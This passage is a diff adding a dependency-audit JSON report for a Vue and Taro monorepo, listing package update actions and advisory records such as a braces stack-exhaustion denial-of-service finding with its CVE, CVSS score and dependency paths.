@@ -1,0 +1,1225 @@
+{
+  "actions": [
+    {
+      "action": "update",
+      "resolves": [
+        {
+          "id": 1241209,
+          "path": "apps__admin>vue>@vue/compiler-dom>@vue/compiler-core>source-map-js",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ],
+      "module": "source-map-js",
+      "target": "1.2.2",
+      "depth": 5
+    },
+    {
+      "action": "update",
+      "resolves": [
+        {
+          "id": 1241210,
+          "path": "apps__mini-program>@tarojs/taro>webpack-dev-server>express>proxy-addr",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ],
+      "module": "proxy-addr",
+      "target": "2.0.8",
+      "depth": 5
+    },
+    {
+      "action": "update",
+      "resolves": [
+        {
+          "id": 1241211,
+          "path": "apps__mini-program>@tarojs/plugin-platform-weapp>@tarojs/service>joi",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1242626,
+          "path": "apps__mini-program>@tarojs/plugin-framework-vue3>vite",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1242655,
+          "path": "apps__mini-program>@tarojs/plugin-framework-vue3>vite",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1242662,
+          "path": "apps__mini-program>@tarojs/plugin-framework-vue3>vite",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1242728,
+          "path": "apps__mini-program>@tarojs/plugin-framework-vue3>vite",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1242734,
+          "path": "apps__mini-program>@tarojs/plugin-framework-vue3>vite",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1242737,
+          "path": "apps__mini-program>@tarojs/plugin-framework-vue3>vite",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ],
+      "module": null,
+      "target": null,
+      "depth": 3
+    },
+    {
+      "action": "update",
+      "resolves": [
+        {
+          "id": 1241221,
+          "path": "apps__mini-program>@tarojs/taro>webpack-dev-server>compression",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ],
+      "module": "compression",
+      "target": "1.8.2",
+      "depth": 4
+    },
+    {
+      "action": "update",
+      "resolves": [
+        {
+          "id": 1241332,
+          "path": "apps__mini-program>@tarojs/taro>webpack-dev-server>launch-editor>shell-quote",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ],
+      "module": "shell-quote",
+      "target": "1.12.0",
+      "depth": 5
+    },
+    {
+      "action": "update",
+      "resolves": [
+        {
+          "id": 1242604,
+          "path": "apps__mini-program>@tarojs/taro>webpack-dev-server>http-proxy-middleware>http-proxy>follow-redirects",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1242605,
+          "path": "apps__mini-program>@tarojs/taro>webpack-dev-server>http-proxy-middleware>http-proxy>follow-redirects",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ],
+      "module": "follow-redirects",
+      "target": "1.16.1",
+      "depth": 6
+    },
+    {
+      "action": "update",
+      "resolves": [
+        {
+          "id": 1242627,
+          "path": "apps__mini-program>@tarojs/taro>webpack-dev-server>launch-editor",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1242656,
+          "path": "apps__mini-program>@tarojs/taro>webpack-dev-server>launch-editor",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1242663,
+          "path": "apps__mini-program>@tarojs/taro>webpack-dev-server>launch-editor",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ],
+      "module": "launch-editor",
+      "target": "2.14.2",
+      "depth": 4
+    },
+    {
+      "action": "review",
+      "module": "braces",
+      "resolves": [
+        {
+          "id": 1240992,
+          "path": "apps__mini-program>@tarojs/helper>chokidar>braces",
+          "dev": false,
+          "bundled": false,
+          "optional": false
+        }
+      ]
+    },
+    {
+      "action": "review",
+      "module": "@vue/server-renderer",
+      "resolves": [
+        {
+          "id": 1241259,
+          "path": "apps__admin>vue>@vue/server-renderer",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ]
+    }
+  ],
+  "advisories": {
+    "1240992": {
+      "findings": [
+        {
+          "version": "3.0.3",
+          "paths": [
+            "apps\\admin > braces@3.0.3",
+            "apps\\mini-program > @tarojs/components@4.3.0 > @tarojs/taro@4.3.0 > @tarojs/helper@4.3.0 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/components@4.3.0 > @tarojs/taro@4.3.0 > @tarojs/helper@4.3.0 > find-yarn-workspace-root@2.0.0 > micromatch@4.0.8 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/components@4.3.0 > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/components@4.3.0 > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > http-proxy-middleware@2.0.10 > micromatch@4.0.8 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/helper@4.3.0 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/helper@4.3.0 > find-yarn-workspace-root@2.0.0 > micromatch@4.0.8 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-framework-vue3@4.3.0 > @tarojs/helper@4.3.0 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-framework-vue3@4.3.0 > @tarojs/helper@4.3.0 > find-yarn-workspace-root@2.0.0 > micromatch@4.0.8 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-framework-vue3@4.3.0 > @tarojs/runner-utils@4.3.0 > @tarojs/helper@4.3.0 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-framework-vue3@4.3.0 > @tarojs/runner-utils@4.3.0 > @tarojs/helper@4.3.0 > find-yarn-workspace-root@2.0.0 > micromatch@4.0.8 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-framework-vue3@4.3.0 > @tarojs/runner-utils@4.3.0 > scss-bundle@3.1.2 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-platform-weapp@4.3.0 > @tarojs/service@4.3.0 > @tarojs/helper@4.3.0 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-platform-weapp@4.3.0 > @tarojs/service@4.3.0 > @tarojs/helper@4.3.0 > find-yarn-workspace-root@2.0.0 > micromatch@4.0.8 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-platform-weapp@4.3.0 > @tarojs/service@4.3.0 > @tarojs/runner-utils@4.3.0 > @tarojs/helper@4.3.0 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-platform-weapp@4.3.0 > @tarojs/service@4.3.0 > @tarojs/runner-utils@4.3.0 > @tarojs/helper@4.3.0 > find-yarn-workspace-root@2.0.0 > micromatch@4.0.8 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/plugin-platform-weapp@4.3.0 > @tarojs/service@4.3.0 > @tarojs/runner-utils@4.3.0 > scss-bundle@3.1.2 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/taro@4.3.0 > @tarojs/helper@4.3.0 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/taro@4.3.0 > @tarojs/helper@4.3.0 > find-yarn-workspace-root@2.0.0 > micromatch@4.0.8 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > chokidar@3.6.0 > braces@3.0.3",
+            "apps\\mini-program > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > http-proxy-middleware@2.0.10 > micromatch@4.0.8 > braces@3.0.3",
+            "apps\\mini-program > braces@3.0.3"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://nvd.nist.gov/vuln/detail/CVE-2026-93687\n- https://github.com/micromatch/braces/issues/70\n- https://github.com/micromatch/braces/blob/3.0.3/lib/compile.js#L49-L53\n- https://github.com/micromatch/braces/blob/3.0.3/lib/expand.js#L102-L105\n- https://github.com/micromatch/braces/blob/3.0.3/lib/parse.js#L38-L40\n- https://www.vulncheck.com/advisories/braces-through-3.0.3-stack-overflow-via-deeply-nested-patterns\n- https://github.com/advisories/GHSA-vfj7-8cjw-p6xm",
+      "created": "2026-09-18T18:31:41.000Z",
+      "id": 1240992,
+      "npm_advisory_id": null,
+      "overview": "braces through 3.0.3 contains a stack overflow vulnerability in the recursive AST walkers that lack depth guards. Attackers can supply deeply nested brace patterns under the character limit to exhaust the call stack and terminate the Node.js process with an uncaught RangeError.",
+      "reported_by": null,
+      "title": "braces vulnerable to stack-exhaustion denial of service through deeply nested patterns",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-93687"
+      ],
+      "access": "public",
+      "severity": "high",
+      "module_name": "braces",
+      "vulnerable_versions": "<=3.0.3",
+      "github_advisory_id": "GHSA-vfj7-8cjw-p6xm",
+      "recommendation": "None",
+      "patched_versions": "<0.0.0",
+      "updated": "2026-10-02T22:36:34.000Z",
+      "cvss": {
+        "score": 7.5,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+      },
+      "cwe": [
+        "CWE-674"
+      ],
+      "url": "https://github.com/advisories/GHSA-vfj7-8cjw-p6xm"
+    },
+    "1241209": {
+      "findings": [
+        {
+          "version": "1.2.1",
+          "paths": [
+            "apps\\admin > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > @intlify/core-base@11.4.8 > @intlify/message-compiler@11.4.8 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > @intlify/core-base@11.4.8 > @intlify/message-compiler@11.4.8 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @feige/ui@link:../../packages/ui > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > @sentry/vue@9.47.1 > pinia@4.0.2 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > @vueuse/shared@15.0.0 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > @vueuse/shared@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > @vueuse/shared@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > @vueuse/shared@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > @vueuse/shared@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > @vueuse/shared@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > @vueuse/shared@15.0.0 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > element-plus@2.14.7 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > pinia@4.0.2 > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > pinia@4.0.2 > vue@3.5.40 > @vue/server-renderer@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > vue@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > @vue/compiler-ssr@3.5.40 > @vue/compiler-dom@3.5.40 > @vue/compiler-core@3.5.40 > source-map-js@1.2.1",
+            "apps\\admin > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > postcss@8.5.28 > source-map-js@1.2.1",
+            "apps\\admin > vue@3.5.40 > @vue/compiler-sfc@3.5.40 > source-map-js@1.2.1",
